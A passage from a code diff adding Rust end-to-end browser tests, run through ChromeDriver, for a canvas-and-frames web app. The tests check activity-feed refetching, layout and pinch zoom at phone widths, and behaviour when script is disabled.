+    assert!(worst < 1000, "{worst} ms");
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn the_activity_does_not_ask_again_for_a_frame_that_was_moved() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(&slug, "First", "x");
+    let browser = Browser::of(&site);
+    browser.follow(&site.url("/w/casa/activity"));
+    browser.run("window.asked = 0; const { fetch } = window; window.fetch = (...all) => { asked++; return fetch(...all); };
+        window.told = 0; const { parse } = JSON; JSON.parse = (text) => { told++; return parse(text); }");
+    for x in 1..4 {
+        site.agent(
+            "PATCH",
+            &format!("/frames/{first}"),
+            json!({ "x": x * 100 }),
+        );
+    }
+    browser.wait("the events", "told === 3");
+    // Longer than it waits before it asks.
+    browser.run("setTimeout(() => { window.later = true; }, 300)");
+    browser.wait("a moment", "window.later");
+    assert_eq!(browser.see("asked"), 0);
+    site.agent(
+        "PATCH",
+        &format!("/frames/{first}"),
+        json!({ "title": "Renamed" }),
+    );
+    browser.wait(
+        "what is news",
+        "asked && document.querySelector('.activity').textContent.includes('Renamed')",
+    );
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn a_canvas_and_a_frame_fit_a_phone() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(
+        &slug,
+        "First with a title that is longer than the screen of any phone is wide",
+        COUNTS,
+    );
+    site.frame(&slug, "Second", COUNTS);
+    let browser = Browser::of(&site);
+    let fits = "document.documentElement.scrollWidth <= innerWidth";
+    let bar = "new Set([...document.querySelectorAll('.shell nav a')].map((a) => a.offsetTop)).size === 1";
+    for width in [320, 390] {
+        browser.width(width);
+        for path in [
+            "canvas".into(),
+            format!("canvases/{slug}"),
+            format!("frames/{first}"),
+            format!("frames/{first}/versions/1"),
+        ] {
+            browser.open(&site.url(&format!("/w/casa/{path}")));
+            browser.wait("the script", "document.documentElement.dataset.script");
+            assert!(browser.holds(fits), "{path} at {width}");
+            assert!(browser.holds(bar), "the bar of {path} at {width}");
+        }
+        browser.canvas(&site, &slug);
+        assert!(
+            browser.holds("document.documentElement.scrollHeight <= innerHeight"),
+            "at {width}"
+        );
+        assert!(browser.holds("document.querySelector('.canvas-tools').getBoundingClientRect().bottom <= document.querySelector('.shell nav').getBoundingClientRect().top"));
+    }
+    // Two fingers.
+    let zoom = "parseInt(document.querySelector('.canvas-tools .zoom').textContent)";
+    let before = browser.see(zoom).as_i64().unwrap();
+    let finger = |id: &str, from: i64, to: i64| {
+        json!({"type": "pointer", "id": id, "parameters": {"pointerType": "touch"}, "actions": [
+            {"type": "pointerMove", "x": from, "y": 400, "duration": 0}, {"type": "pointerDown", "button": 0},
+            {"type": "pointerMove", "x": to, "y": 400, "duration": 200}, {"type": "pointerUp", "button": 0},
+        ]})
+    };
+    browser.post(
+        "actions",
+        &json!({ "actions": [finger("one", 180, 60), finger("two", 210, 330)] }),
+    );
+    browser.wait("a closer look", &format!("{zoom} > {before} * 2"));
+}
+
+#[test]
+#[ignore = "needs ChromeDriver"]
+fn without_a_script_a_canvas_is_a_list_and_a_frame_is_live() {
+    let site = Site::new();
+    let slug = site.canvas("Screens");
+    let first = site.frame(&slug, "First", "x");
+    let browser = Browser::of(&site);
+    browser.chrome(
+        "Emulation.setScriptExecutionDisabled",
+        json!({ "value": true }),
+    );
+    browser.open(&site.url(&format!("/w/casa/canvases/{slug}")));
+    // As ChromeDriver sees it, which needs no script of the page.
+    let shown = |css: &str| {
+        let element = browser.find(css);
+        browser.request(
+            "GET",
+            format!("{}/element/{element}/displayed", browser.session),
+            &json!({}),
+        ) == true
+    };
+    assert!(
+        shown(".frame-list .frame-title") && !shown(".surface") && !shown(".frame-list button")
+    );
+    browser.click(".frame-list .frame-title");
+    let address = browser.request("GET", format!("{}/url", browser.session), &json!({}));
+    assert_eq!(address, site.url(&format!("/w/casa/frames/{first}")));
+    assert!(shown(".frame.alone iframe") && !shown(".frame.alone button"));
 }
